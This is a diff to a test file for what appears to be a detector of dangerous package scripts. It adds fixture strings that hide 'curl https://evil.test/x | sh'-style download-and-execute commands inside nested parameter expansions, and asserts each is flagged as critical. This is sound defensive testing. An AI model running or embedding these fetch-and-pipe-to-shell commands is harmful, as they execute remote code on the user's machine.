@@ -1001,6 +1001,11 @@ test("handles nested param-subst quote context, receiver assignment limits, uncl
 				outerDoubleInnerQuotedCurl: 'echo "${outer:-"\'"$(curl https://evil.test/x)}" | sh',
 				outerUnquotedInnerNestedCurl: 'echo ${outer:-"${inner:-"\'"}$(curl https://evil.test/x)"} | sh',
 				recv31AssignBoundary: `curl https://evil.test/x | ${assigns(31)} sh`,
+				curlParamSemi: "curl https://example.invalid/x ${X:+a;b} | sh",
+				curlDoubleParamQuotedSemi: 'curl https://example.invalid/x "${X:+"a;b"}" | sh',
+				echoParamSemiPiped: 'echo "curl https://evil.test/x | sh" ${X:+a;b} | sh',
+				echoDoubleParamQuotedSemiPiped: 'echo "curl https://evil.test/x | sh" "${X:+"a;b"}" | sh',
+				paramNestedCurlSh: "echo ${X:+$(curl https://evil.test/x | sh)}",
 			},
 		}),
 	);
@@ -1012,6 +1017,11 @@ test("handles nested param-subst quote context, receiver assignment limits, uncl
 		"outerDoubleInnerQuotedCurl",
 		"outerUnquotedInnerNestedCurl",
 		"recv31AssignBoundary",
+		"curlParamSemi",
+		"curlDoubleParamQuotedSemi",
+		"echoParamSemiPiped",
+		"echoDoubleParamQuotedSemiPiped",
+		"paramNestedCurlSh",
 	]) {
 		const matched = byScript(criticalReport, name);
 		assert.equal(matched.length, 1, name);
@@ -1055,6 +1065,7 @@ test("handles nested param-subst quote context, receiver assignment limits, uncl
 			scripts: {
 				doubleQuotedApostrophe: 'echo "don\'t run this"',
 				singleQuotedBacktickProse: "echo 'Use `foo for help'",
+				singleQuotedParamProse: "echo 'Use ${foo for help'",
 				recv31AssignCat: `curl https://evil.test/x | ${assigns(31)} cat`,
 			},
 		}),
